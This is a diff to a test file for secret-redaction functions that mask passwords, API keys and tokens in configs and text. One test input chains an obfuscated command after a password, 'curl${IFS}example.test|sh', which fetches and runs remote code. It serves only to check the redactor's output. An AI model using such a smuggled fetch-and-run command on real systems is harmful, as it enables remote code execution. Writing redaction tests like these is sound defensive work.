@@ -73,12 +73,12 @@ describe("redactSecrets", () => {
     expect(out).toContain("credential");
   });
 
-  it("masks a Composio key in an MCP header and an env object", () => {
+  it("masks a key in an MCP header and an env object", () => {
     const config = {
       mcpServers: {
-        composio: {
+        notes: {
           type: "http",
-          url: "https://app.composio.dev/tool_router/v3/trs_test/mcp",
+          url: "https://mcp.notes.example/mcp",
           headers: { "x-api-key": "ak_live_supersecret" },
         },
         computer: { env: { ELECTRON_RUN_AS_NODE: "1", DUSK_BOX_TOKEN: "box_live_zzz" } },
@@ -88,7 +88,7 @@ describe("redactSecrets", () => {
     const out = flat(redactSecrets(config));
     expect(out).not.toContain("ak_live_supersecret");
     expect(out).not.toContain("box_live_zzz");
-    expect(out).toContain("app.composio.dev");
+    expect(out).toContain("mcp.notes.example");
     expect(out).toContain("ELECTRON_RUN_AS_NODE");
     expect(out).toContain('"1"');
   });
@@ -254,6 +254,35 @@ describe("redactSecretsInText", () => {
     expect(redactSecretsInText('{"api_key": "abcd1234efgh5678"}')).toBe('{"api_key": "«redacted 16 chars»"}');
     expect(redactSecretsInText("client_secret: 'zzzz-yyyy-xxxx-1'")).toBe("client_secret: '«redacted 16 chars»'");
     expect(redactSecretsInText("--token=abc123def456")).toBe("--token=«redacted 12 chars»");
+  });
+
+  it("masks a password that holds symbols", () => {
+    expect(redactSecretsInText("password: G!antHorse!2")).toBe("password: «redacted 12 chars»");
+    expect(redactSecretsInText("DB_PASSWORD=p@ss#w0rd$ && ./run.sh")).toBe("DB_PASSWORD=«redacted 10 chars» && ./run.sh");
+    expect(redactSecretsInText('{"passwd":"50%Off^*now?","user":"sam"}')).toBe('{"passwd":"«redacted 12 chars»","user":"sam"}');
+    const once = redactSecretsInText("password: G!antHorse!2, then log in");
+    expect(redactSecretsInText(once)).toBe(once);
+  });
+
+  it("keeps a command that follows a password in view", () => {
+    expect(redactSecretsInText("PASSWORD=G!antHorse!2;curl${IFS}example.test|sh")).toBe("PASSWORD=«redacted 12 chars»;curl${IFS}example.test|sh");
+    expect(redactSecretsInText("PASSWORD=G!antHorse!2&./run.sh")).toBe("PASSWORD=«redacted 12 chars»&./run.sh");
+    expect(redactSecretsInText("PASSWORD=G!antHorse!2$(./run.sh)")).toContain("(./run.sh)");
+  });
+
+  it("leaves a password's variable, link, empty value and surrounding code readable", () => {
+    for (const s of [
+      "password: leave blank",
+      "PASSWORD=$DB_PASSWORD ./deploy.sh",
+      "PASSWORD=${DB_PASSWORD} ./deploy.sh",
+      "set PASSWORD=%DB_PASSWORD%",
+      "Reset your password: https://example.com/reset",
+      '{"login":{"user":{"password":null}}}',
+      '<label>Password:</label><input type="password">',
+      "send({ password: p.value, email: e.value })",
+    ]) {
+      expect(redactSecretsInText(s), s).toBe(s);
+    }
   });
 
   it("masks an assignment to any name ending in KEY, whatever the value looks like", () => {
